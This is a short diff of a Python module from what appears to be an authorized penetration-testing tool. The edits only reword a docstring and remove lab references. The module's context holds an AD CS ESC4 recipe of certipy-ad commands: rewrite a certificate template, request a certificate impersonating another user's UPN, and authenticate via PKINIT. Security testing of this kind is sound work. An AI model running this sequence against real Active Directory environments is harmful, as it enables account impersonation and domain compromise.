@@ -3,7 +3,7 @@
 The Certipy 5 command first saves the original configuration and applies its
 ESC1 default. Rollback writes the saved JSON and independently saves a fresh
 snapshot; equality of the two snapshots verifies restoration. Certificate key
-material is removed separately. GOAD proved the full path on 2026-11-29.
+material is removed separately. The full path was proved in an authorized lab.
 """
 from __future__ import annotations
 
@@ -31,7 +31,7 @@ class ADCSESC4Executor(ADCSRequestExecutor):
     template_default = ""
     template_description = ("The certificate template whose PKI configuration will be "
                             "rewritten (an ESC4 writable-ACL template).")
-    recipe_ref = ("GOAD-verified ADCS-ESC4: certipy-ad template -template <T> "
+    recipe_ref = ("ADCS-ESC4: certipy-ad template -template <T> "
                   "-save-configuration <original.json> ; certipy-ad template "
                   "-write-default-configuration -no-save -force ; certipy-ad req "
                   "-template <T> -upn <impersonate> -> auth (PKINIT) "
